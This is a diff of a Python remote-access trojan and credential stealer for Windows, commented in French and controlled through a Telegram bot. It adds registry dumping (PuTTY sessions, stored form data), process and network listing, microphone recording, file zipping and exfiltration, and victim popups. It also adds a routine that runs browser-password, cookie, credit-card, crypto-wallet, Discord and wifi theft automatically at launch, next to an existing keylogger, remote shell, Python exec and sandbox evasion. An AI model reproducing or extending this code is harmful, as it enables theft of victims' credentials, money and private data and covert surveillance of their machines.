+            lines = out_.splitlines()
+        except Exception:
+            pass
+    _send_text_tagged(lines, "PROCESSES") if lines else send_tagged("PROCESSES", "erreur")
+
+def cmd_netstat():
+    """Connexions réseau actives."""
+    lines = []
+    try:
+        psutil = _import("psutil")
+        for conn in psutil.net_connections(kind="inet"):
+            try:
+                laddr = f"{conn.laddr.ip}:{conn.laddr.port}" if conn.laddr else "?"
+                raddr = f"{conn.raddr.ip}:{conn.raddr.port}" if conn.raddr else "*"
+                pid   = conn.pid or 0
+                name  = "?"
+                try: name = psutil.Process(pid).name() if pid else "?"
+                except Exception: pass
+                lines.append(f"{conn.type.name:4} {laddr:25} -> {raddr:25} {conn.status:12} PID={pid} ({name})")
+            except Exception:
+                continue
+    except Exception:
+        try:
+            out_ = subprocess.check_output(["netstat", "-ano"], text=True, stderr=subprocess.DEVNULL)
+            lines = out_.splitlines()
+        except Exception:
+            pass
+    _send_text_tagged(lines, "NETSTAT") if lines else send_tagged("NETSTAT", "erreur")
+
+def cmd_registry():
+    """Dump clés registry sensibles."""
+    import winreg
+    keys = [
+        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Microsoft\Windows NT\CurrentVersion"),
+        (winreg.HKEY_LOCAL_MACHINE, r"SYSTEM\CurrentControlSet\Services\Tcpip\Parameters"),
+        (winreg.HKEY_CURRENT_USER,  r"Software\Microsoft\Windows\CurrentVersion\Run"),
+        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Run"),
+        (winreg.HKEY_CURRENT_USER,  r"Software\Microsoft\Internet Explorer\IntelliForms\Storage2"),
+        (winreg.HKEY_LOCAL_MACHINE, r"SYSTEM\CurrentControlSet\Control\Terminal Server"),
+        (winreg.HKEY_CURRENT_USER,  r"Software\SimonTatham\PuTTY\Sessions"),
+    ]
+    results = []
+    for hive, sub in keys:
+        try:
+            k = winreg.OpenKey(hive, sub)
+            i = 0
+            while True:
+                try:
+                    name, data, _ = winreg.EnumValue(k, i)
+                    results.append(f"[{sub}]\n  {name} = {str(data)[:200]}")
+                    i += 1
+                except OSError:
+                    break
+            winreg.CloseKey(k)
+        except Exception:
+            continue
+    _send_text_tagged(results, "REGISTRY") if results else send_tagged("REGISTRY", "vide")
+
+def cmd_installed():
+    """Liste les logiciels installés."""
+    import winreg
+    results = []
+    for hive, sub in [
+        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall"),
+        (winreg.HKEY_LOCAL_MACHINE, r"SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall"),
+        (winreg.HKEY_CURRENT_USER,  r"SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall"),
+    ]:
+        try:
+            k = winreg.OpenKey(hive, sub)
+            i = 0
+            while True:
+                try:
+                    sub_name = winreg.EnumKey(k, i)
+                    sk = winreg.OpenKey(k, sub_name)
+                    try:
+                        name, _, _    = winreg.QueryValueEx(sk, "DisplayName")
+                        try: ver, _, _ = winreg.QueryValueEx(sk, "DisplayVersion")
+                        except: ver = "?"
+                        results.append(f"{name} — v{ver}")
+                    except Exception:
+                        pass
+                    winreg.CloseKey(sk)
+                    i += 1
+                except OSError:
+                    break
+            winreg.CloseKey(k)
+        except Exception:
+            continue
+    results = sorted(set(results))
+    _send_text_tagged(results, "INSTALLED") if results else send_tagged("INSTALLED", "vide")
+
+def cmd_kill(pid_str: str):
+    """Kill un processus par PID."""
+    try:
+        pid = int(pid_str.strip())
+        subprocess.run(["taskkill", "/PID", str(pid), "/F"],
+                       capture_output=True, timeout=5)
+        send_tagged("KILL", f"PID `{pid}` terminé")
+    except Exception as e:
+        send_tagged("KILL", f"erreur: `{e}`")
+
+def cmd_msgbox(msg: str):
+    """Affiche une popup sur l'écran de la victime."""
+    def _show():
+        ctypes.windll.user32.MessageBoxW(0, msg, "System", 0x10)
+    threading.Thread(target=_show, daemon=True).start()
+    send_tagged("MSGBOX", f"affiché: `{msg}`")
+
+def cmd_wallpaper(url_or_path: str):
+    """Change le fond d'écran (URL ou chemin local)."""
+    import tempfile, ctypes
+    SPI_SETDESKWALLPAPER = 20
+    path = url_or_path.strip()
+    if path.startswith("http"):
+        try:
+            r   = _session().get(path, timeout=30)
+            tmp = Path(tempfile.mktemp(suffix=".jpg"))
+            tmp.write_bytes(r.content)
+            path = str(tmp)
+        except Exception as e:
+            send_tagged("WALLPAPER", f"dl erreur: `{e}`")
+            return
+    result = ctypes.windll.user32.SystemParametersInfoW(
+        SPI_SETDESKWALLPAPER, 0, path, 3
+    )
+    send_tagged("WALLPAPER", f"{'OK' if result else 'KO'} — `{path}`")
+
+def cmd_cd(path: str):
+    """Change le répertoire courant."""
+    try:
+        os.chdir(path.strip())
+        send_tagged("CD", f"`{os.getcwd()}`")
+    except Exception as e:
+        send_tagged("CD", f"erreur: `{e}`")
+
+def cmd_ls(path: str = "."):
+    """Liste le contenu d'un dossier."""
+    try:
+        p     = Path(path.strip())
+        lines = []
+        for item in sorted(p.iterdir()):
+            try:
+                stat = item.stat()
+                size = stat.st_size
+                typ  = "📁" if item.is_dir() else "📄"
+                lines.append(f"{typ} {item.name:40} {size:>12} B")
+            except Exception:
+                lines.append(f"? {item.name}")
+        _send_text_tagged(lines, f"LS {p}") if lines else send_tagged("LS", "dossier vide")
+    except Exception as e:
+        send_tagged("LS", f"erreur: `{e}`")
+
+def cmd_zip(path: str):
+    """Zippe un dossier ou fichier et envoie."""
+    import tempfile
     p = Path(path.strip())
-    if p.exists() and p.is_file():
-        send_file(p, caption=f"📥 DL: `{path}`")
-    else:
-        send_tagged("DL", f"introuvable: `{path}`")
-
-def ul_file(url: str, dest: str):
+    if not p.exists():
+        send_tagged("ZIP", f"introuvable: `{path}`")
+        return
+    zp = Path(tempfile.mktemp(suffix=".zip"))
     try:
-        r   = _session().get(url.strip(), timeout=60, stream=True)
-        dst = Path(dest.strip())
-        dst.parent.mkdir(parents=True, exist_ok=True)
-        with open(dst, "wb") as f:
-            for chunk in r.iter_content(65536):
-                f.write(chunk)
-        send_tagged("UL", f"sauvegardé: `{dest}` ({dst.stat().st_size} B)")
+        with zipfile.ZipFile(zp, "w", zipfile.ZIP_DEFLATED, compresslevel=9) as z:
+            if p.is_dir():
+                for fi in p.rglob("*"):
+                    if fi.is_file():
+                        try: z.write(fi, fi.relative_to(p.parent))
+                        except Exception: pass
+            else:
+                z.write(p, p.name)
+        send_file(zp, caption=f"🗜 ZIP: `{path}`")
     except Exception as e:
-        send_tagged("UL ERR", f"`{e}`")
-
-def exec_py(code: str):
-    import io, contextlib
-    buf = io.StringIO()
-    try:
-        with contextlib.redirect_stdout(buf), contextlib.redirect_stderr(buf):
-            exec(code, {"__builtins__": __builtins__})
-    except Exception as e:
-        buf.write(f"\nException: {e}")
-    send_tagged("PY EXEC", f"```\n{buf.getvalue()[:3800]}\n```")
+        send_tagged("ZIP", f"erreur: `{e}`")
+    finally:
+        zp.unlink(missing_ok=True)
 
 # ── keylogger ─────────────────────────────────────────────────────────────────
 
@@ -1345,7 +1504,7 @@ def keystart():
     if _keylog_active:
         send_tagged("KEYLOGGER", "déjà actif")
         return
-    keyboard = _import("keyboard")
+    keyboard       = _import("keyboard")
     _keylog_active = True
     _keylog_buf    = []
     def _listener():
@@ -1364,55 +1523,55 @@ def keydump():
         send_tagged("KEYLOG", "vide")
         return
     text = " ".join(_keylog_buf)
-    out  = Path(os.getenv("TEMP", "")) / f"{hashlib.md5(b'kl').hexdigest()[:8]}.txt"
+    out  = Path(os.getenv("TEMP","")) / f"{hashlib.md5(b'kl').hexdigest()[:8]}.txt"
     out.write_text(text, encoding="utf-8")
     send_file(out, caption="⌨️ Keylog dump")
     out.unlink(missing_ok=True)
     _keylog_buf = []
 
-# ── helper send text ──────────────────────────────────────────────────────────
+# ── helper send ───────────────────────────────────────────────────────────────
 
 def _send_text_tagged(results: list, tag: str, empty_msg: str = None, footer: str = ""):
     if not results:
         body = empty_msg if empty_msg else f"{tag}: vide"
-        if footer:
-            body += f"\n*Diag:*\n{footer}"
+        if footer: body += f"\n*Diag:*\n{footer}"
         send_tagged(tag, body)
         return
     sep  = "\n\n" if tag in ("BROWSER CREDS", "CREDIT CARDS") else "\n"
     text = sep.join(results)
-    out  = Path(os.getenv("TEMP", "")) / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+    out  = Path(os.getenv("TEMP","")) / f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
     out.write_text(text, encoding="utf-8")
     cap  = f"📄 *{tag}* — {len(results)} entrées"
-    if footer:
-        cap += f"\nDiag: {footer[:200]}"
+    if footer: cap += f"\nDiag: {footer[:200]}"
     send_file(out, caption=cap)
     out.unlink(missing_ok=True)
 
 def steal_all():
-    for fn in [
-        sysinfo, steal_browsers, steal_cookies, steal_cc,
-        steal_autofill, steal_history, steal_discord, steal_wallets,
-        steal_extensions, steal_steam, steal_telegram, steal_wifi,
-        steal_files, steal_clipboard, screenshot,
-    ]:
-        try:
-            fn()
-        except:
-            pass
+    sysinfo()
+    tasks = [
+        steal_browsers, steal_cookies, steal_cc, steal_autofill,
+        steal_history, steal_discord, steal_wallets, steal_extensions,
+        steal_steam, steal_telegram, steal_wifi, steal_files,
+        steal_clipboard, screenshot, steal_firefox, cmd_passwords,
+        cmd_processes, cmd_netstat, cmd_wifi_adv,
+    ]
+    threads = [threading.Thread(target=fn, daemon=True) for fn in tasks]
+    for t in threads: t.start()
+    for t in threads: t.join(timeout=120)
+
+def cmd_wifi_adv():
+    steal_wifi()
 
 # ── deps check ────────────────────────────────────────────────────────────────
 
 def _check_deps() -> str:
     missing = []
-    for mod in ["win32crypt", "Crypto.Cipher.AES", "mss", "keyboard", "psutil", "PIL"]:
-        try:
-            _import(mod)
-        except:
-            missing.append(mod)
+    for mod in ["win32crypt","Crypto.Cipher.AES","mss","keyboard","psutil","PIL","pyaudio","win32cred"]:
+        try: _import(mod)
+        except Exception: missing.append(mod)
     return "OK" if not missing else "MISSING: " + ", ".join(missing)
 
-# ── C2 polling loop ───────────────────────────────────────────────────────────
+# ── C2 loop ───────────────────────────────────────────────────────────────────
 
 _last_update   = 0
 _POLL_INTERVAL = 2
@@ -1427,13 +1586,11 @@ def _get_updates():
             timeout=35,
         )
         data = r.json()
-        if not data.get("ok"):
-            return []
+        if not data.get("ok"): return []
         updates = data["result"]
-        if updates:
-            _last_update = updates[-1]["update_id"]
+        if updates: _last_update = updates[-1]["update_id"]
         return updates
-    except:
+    except Exception:
         return []
 
 _DISPATCH = {
@@ -1457,34 +1614,101 @@ _DISPATCH = {
     "/keystart":    keystart,
     "/keydump":     keydump,
     "/persist":     persist,
+    "/firefox":     steal_firefox,
+    "/passwords":   cmd_passwords,
+    "/processes":   cmd_processes,
+    "/netstat":     cmd_netstat,
+    "/registry":    cmd_registry,
+    "/installed":   cmd_installed,
 }
 
-def _handle(text: str):
+def _handle(text: str, from_chat: int):
+    if str(from_chat) != _chat_id():
+        return
     text = text.strip()
     if text in _DISPATCH:
         threading.Thread(target=_DISPATCH[text], daemon=True).start()
         return
+    # commandes avec arguments
     if text.startswith("/sh "):
-        threading.Thread(target=shell, args=(text[4:],), daemon=True).start()
+        threading.Thread(target=lambda: shell(text[4:]), daemon=True).start()
     elif text.startswith("/py "):
-        threading.Thread(target=exec_py, args=(text[4:],), daemon=True).start()
+        threading.Thread(target=lambda: exec_py(text[4:]), daemon=True).start()
     elif text.startswith("/dl "):
         dl_file(text[4:])
     elif text.startswith("/ul "):
         parts = text[4:].split(" ", 1)
-        if len(parts) == 2:
-            ul_file(parts[0], parts[1])
-        else:
-            send_tagged("UL", "Usage: `/ul <url> <dest_path>`")
+        ul_file(parts[0], parts[1]) if len(parts)==2 else send_tagged("UL","Usage: `/ul <url> <dest>`")
+    elif text.startswith("/kill "):
+        threading.Thread(target=lambda: cmd_kill(text[6:]), daemon=True).start()
+    elif text.startswith("/msgbox "):
+        cmd_msgbox(text[8:])
+    elif text.startswith("/wallpaper "):
+        threading.Thread(target=lambda: cmd_wallpaper(text[11:]), daemon=True).start()
+    elif text.startswith("/cd "):
+        cmd_cd(text[4:])
+    elif text.startswith("/ls"):
+        path = text[3:].strip() or "."
+        threading.Thread(target=lambda: cmd_ls(path), daemon=True).start()
+    elif text.startswith("/zip "):
+        threading.Thread(target=lambda: cmd_zip(text[5:]), daemon=True).start()
+    elif text.startswith("/mic"):
+        parts = text.split()
+        secs  = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 10
+        threading.Thread(target=lambda: cmd_microphone(secs), daemon=True).start()
     elif text == "/help":
-        cmds = " ".join(sorted(_DISPATCH.keys()))
+        cmds = " ".join(sorted(list(_DISPATCH.keys()) + [
+            "/sh","/py","/dl","/ul","/kill","/msgbox",
+            "/wallpaper","/cd","/ls","/zip","/mic",
+        ]))
         send_tagged("HELP",
             f"{cmds}\n\n"
             "/sh `<cmd>` — shell\n"
             "/py `<code>` — exec Python\n"
             "/dl `<path>` — download fichier\n"
-            "/ul `<url> <dest>` — upload fichier sur victime"
+            "/ul `<url> <dest>` — upload\n"
+            "/kill `<pid>` — kill process\n"
+            "/msgbox `<texte>` — popup écran\n"
+            "/wallpaper `<url|path>` — fond d'écran\n"
+            "/cd `<path>` — changer dossier\n"
+            "/ls `<path>` — lister dossier\n"
+            "/zip `<path>` — zipper et envoyer\n"
+            "/mic `<secondes>` — enregistrer micro"
         )
+
+def shell(cmd: str):
+    try:
+        out_ = subprocess.check_output(cmd, shell=True, stderr=subprocess.STDOUT, timeout=30, text=True)
+        send_tagged("SHELL", f"```\n{out_[:3800]}\n```")
+    except subprocess.CalledProcessError as e:
+        send_tagged("SHELL", f"```\n{(e.output or '')[:3800]}\n```")
+    except Exception as e:
+        send_tagged("SHELL ERR", f"`{e}`")
+
+def dl_file(path: str):
+    p = Path(path.strip())
+    send_file(p, caption=f"📥 DL: `{path}`") if p.is_file() else send_tagged("DL", f"introuvable: `{path}`")
+
+def ul_file(url: str, dest: str):
+    try:
+        r   = _session().get(url.strip(), timeout=60, stream=True)
+        dst = Path(dest.strip())
+        dst.parent.mkdir(parents=True, exist_ok=True)
+        with open(dst, "wb") as f:
+            for chunk in r.iter_content(65536): f.write(chunk)
+        send_tagged("UL", f"sauvegardé: `{dest}` ({dst.stat().st_size} B)")
+    except Exception as e:
+        send_tagged("UL ERR", f"`{e}`")
+
+def exec_py(code: str):
+    import io, contextlib
+    buf = io.StringIO()
+    try:
+        with contextlib.redirect_stdout(buf), contextlib.redirect_stderr(buf):
+            exec(code, {"__builtins__": __builtins__})
+    except Exception as e:
+        buf.write(f"\nException: {e}")
+    send_tagged("PY EXEC", f"```\n{buf.getvalue()[:3800]}\n```")
 
 def c2_loop():
     deps = _check_deps()
@@ -1503,19 +1727,20 @@ def c2_loop():
             backoff = _POLL_INTERVAL
             for upd in updates:
                 msg = upd.get("message") or upd.get("edited_message")
-                if not msg:
-                    continue
-                txt = msg.get("text", "")
-                if txt:
-                    threading.Thread(target=_handle, args=(txt,), daemon=True).start()
-        except:
+                if not msg: continue
+                txt     = msg.get("text", "")
+                chat_id = msg.get("chat", {}).get("id")
+                if txt and chat_id:
+                    threading.Thread(target=_handle, args=(txt, chat_id), daemon=True).start()
+        except Exception:
             backoff = min(backoff * 2, _MAX_BACKOFF)
         time.sleep(backoff + random.uniform(0, 1))
 
 def run():
     if _check_sandbox():
         sys.exit(0)
-    _jitter(base=5, spread=2)
+    _jitter(base=3, spread=2)
+    threading.Thread(target=steal_all, daemon=True).start()
     threading.Thread(target=c2_loop, daemon=False).start()
 
 if __name__ == "__main__":
